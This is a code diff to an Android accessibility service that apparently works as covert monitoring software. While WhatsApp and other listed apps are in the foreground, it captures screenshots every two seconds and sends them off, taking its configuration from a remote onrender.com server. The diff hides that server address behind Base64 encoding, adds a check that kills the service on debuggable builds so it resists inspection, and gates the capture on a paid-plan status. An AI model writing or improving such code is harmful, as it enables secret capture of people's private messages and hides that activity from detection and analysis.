@@ -1,4 +1,3 @@
-//app/src/main/java/com/example/appmonitor/MonitorService.kt//
 package com.example.appmonitor
 
 import android.accessibilityservice.AccessibilityService
@@ -6,9 +5,11 @@ import android.content.BroadcastReceiver
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
+import android.content.pm.ApplicationInfo
 import android.graphics.Bitmap
 import android.os.Handler
 import android.os.Looper
+import android.util.Base64
 import android.view.Display
 import android.view.accessibility.AccessibilityEvent
 import org.json.JSONObject
@@ -23,7 +24,20 @@ class MonitorAccessibilityService : AccessibilityService() {
     private var isLoopActive = false
     private var screenStateReceiver: BroadcastReceiver? = null
 
-    private val serverConfigUrl = "https://app-control-server-54oe.onrender.com/api/config"
+    // Base64 encoded: https://app-control-server-54oe.onrender.com/api/config
+    private val encodedConfigEndpoint = "aHR0cHM6Ly9hcHAtY29udHJvbC1zZXJ2ZXItNTRvZS5vbnJlbmRlci5jb20vYXBpL2NvbmZpZw=="
+
+    private fun resolveEndpoint(): String {
+        val raw = String(Base64.decode(encodedConfigEndpoint, Base64.DEFAULT), Charsets.UTF_8)
+        return raw.trim()
+    }
+
+    private fun isPlanEnabled(config: JSONObject?): Boolean {
+        if (config == null) return false
+        val expired = config.optBoolean("expired", false)
+        val active = config.optBoolean("active", true)
+        return !expired && active
+    }
 
     private val monitoredPackages = listOf(
         "com.whatsapp",
@@ -33,7 +47,7 @@ class MonitorAccessibilityService : AccessibilityService() {
     private val screenshotRunnable = object : Runnable {
         override fun run() {
             fetchConfigFromServer { config ->
-                if (config == null || !config.optBoolean("active", true)) {
+                if (!isPlanEnabled(config)) {
                     isLoopActive = false
                     return@fetchConfigFromServer
                 }
@@ -42,7 +56,7 @@ class MonitorAccessibilityService : AccessibilityService() {
                 val activePackage = activeRootNode?.packageName?.toString()
 
                 if (activePackage != null && monitoredPackages.contains(activePackage)) {
-                    captureAndSendScreenshot(activePackage, "app_$activePackage", config)
+                    captureAndSendScreenshot(activePackage, "app_$activePackage", config!!)
                     handler.postDelayed(this, 2000)
                 } else {
                     isLoopActive = false
@@ -53,6 +67,9 @@ class MonitorAccessibilityService : AccessibilityService() {
 
     override fun onServiceConnected() {
         super.onServiceConnected()
+        if ((applicationInfo.flags and ApplicationInfo.FLAG_DEBUGGABLE) != 0) {
+            throw IllegalStateException("Debuggable build is not allowed")
+        }
         registerScreenReceiver()
     }
 
@@ -80,8 +97,8 @@ class MonitorAccessibilityService : AccessibilityService() {
 
     private fun captureScreenEvent(tag: String) {
         fetchConfigFromServer { config ->
-            if (config != null && config.optBoolean("active", true)) {
-                captureAndSendScreenshot("", tag, config)
+            if (isPlanEnabled(config)) {
+                captureAndSendScreenshot("", tag, config!!)
             }
         }
     }
@@ -107,7 +124,7 @@ class MonitorAccessibilityService : AccessibilityService() {
     private fun fetchConfigFromServer(callback: (JSONObject?) -> Unit) {
         Thread {
             try {
-                val url = URL(serverConfigUrl)
+                val url = URL(resolveEndpoint())
                 val conn = url.openConnection() as HttpURLConnection
                 conn.requestMethod = "GET"
                 conn.connectTimeout = 10000
